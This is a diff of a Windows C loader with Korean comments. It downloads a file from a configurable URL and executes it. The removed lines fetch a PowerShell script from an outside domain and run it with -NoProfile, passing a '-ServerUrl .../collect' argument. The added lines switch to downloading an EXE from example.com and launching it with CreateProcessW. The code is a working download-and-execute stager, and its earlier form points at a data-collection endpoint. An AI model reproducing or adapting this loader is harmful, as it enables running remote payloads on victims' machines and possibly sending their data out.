@@ -15,13 +15,13 @@
 #pragma comment(lib, "ole32.lib")
 
 #ifndef LOADER_URL
-#define LOADER_URL L"https://candy3157.cloud/downloads/b-hamo.ps1"
+#define LOADER_URL L"https://example.com/downloads/b-hamo.exe"
 #endif
 
 static const wchar_t *kUrl          = LOADER_URL;
 
-/* 다운로드한 스크립트에 전달할 인자. */
-static const wchar_t *kScriptArgs   = L"-ServerUrl \"http://192.168.0.2:9000/collect\"";
+/* EXE에 전달할 인자가 있으면 이 값을 수정한다. */
+static const wchar_t *kExeArgs = L"";
 
 #ifndef ALLOW_HTTP
 #define ALLOW_HTTP 0
@@ -217,33 +217,26 @@ done:
     return ok;
 }
 
-/* 다운로드한 .ps1을 PowerShell로 실행하고 종료 코드를 돌려준다. */
-static BOOL run_script(const wchar_t *scriptPath, const wchar_t *workDir,
-                       DWORD *exitCode)
+/* 다운로드한 EXE를 직접 실행하고 종료 코드를 돌려준다. */
+static BOOL run_exe(const wchar_t *exePath, const wchar_t *workDir,
+                    DWORD *exitCode)
 {
-    wchar_t exe[MAX_PATH] = { 0 };
     wchar_t cmd[MAX_PATH * 2 + 512] = { 0 };
     STARTUPINFOW si = { 0 };
     PROCESS_INFORMATION pi = { 0 };
     DWORD waitResult;
-    UINT n;
     BOOL ok = FALSE;
 
-    n = GetSystemDirectoryW(exe, ARRAYSIZE(exe));
-    if (!n || n >= ARRAYSIZE(exe) ||
-        FAILED(StringCchCatW(exe, ARRAYSIZE(exe),
-                             L"\\WindowsPowerShell\\v1.0\\powershell.exe")) ||
-        FAILED(StringCchPrintfW(cmd, ARRAYSIZE(cmd),
-                                L"\"%s\" -NoProfile -File \"%s\" %s",
-                                exe, scriptPath, kScriptArgs))) {
-        err(L"[!] PowerShell 명령 구성 실패\n");
+    if (FAILED(StringCchPrintfW(cmd, ARRAYSIZE(cmd),
+                                L"\"%s\" %s", exePath, kExeArgs))) {
+        err(L"[!] EXE 명령 구성 실패\n");
         return FALSE;
     }
 
     si.cb = sizeof(si);
-    if (!CreateProcessW(exe, cmd, NULL, NULL, FALSE, 0, NULL, workDir,
+    if (!CreateProcessW(exePath, cmd, NULL, NULL, FALSE, 0, NULL, workDir,
                         &si, &pi)) {
-        err(L"[!] PowerShell 실행 실패 (%lu)\n", GetLastError());
+        err(L"[!] EXE 실행 실패 (%lu)\n", GetLastError());
         return FALSE;
     }
 
@@ -255,7 +248,7 @@ static BOOL run_script(const wchar_t *scriptPath, const wchar_t *workDir,
             err(L"[!] 종료 코드 조회 실패 (%lu)\n", GetLastError());
         }
     } else {
-        err(L"[!] PowerShell 종료 대기 실패 (%lu)\n", GetLastError());
+        err(L"[!] EXE 종료 대기 실패 (%lu)\n", GetLastError());
     }
 
     CloseHandle(pi.hThread);
@@ -285,7 +278,7 @@ int wmain(void)
     StringCchCopyW(name, ARRAYSIZE(name), PathFindFileNameW(kUrl));
     q = StrStrIW(name, L"?");
     if (q) *q = L'\0';
-    if (!*name) StringCchCopyW(name, ARRAYSIZE(name), L"downloaded.ps1");
+    if (!*name) StringCchCopyW(name, ARRAYSIZE(name), L"downloaded.exe");
 
     StringCchPrintfW(dest, ARRAYSIZE(dest), L"%s\\%s", dir, name);
 
@@ -307,9 +300,9 @@ int wmain(void)
     err(L"[*] 크기 : %lu bytes\n", size);
 
     DWORD exitCode = 0;
-    err(L"[*] PowerShell 스크립트 실행 중...\n");
-    if (!run_script(dest, dir, &exitCode))
+    err(L"[*] EXE 실행 중...\n");
+    if (!run_exe(dest, dir, &exitCode))
         return 1;
-    err(L"[*] PowerShell 종료 코드: %lu\n", exitCode);
+    err(L"[*] EXE 종료 코드: %lu\n", exitCode);
     return (int)exitCode;
 }
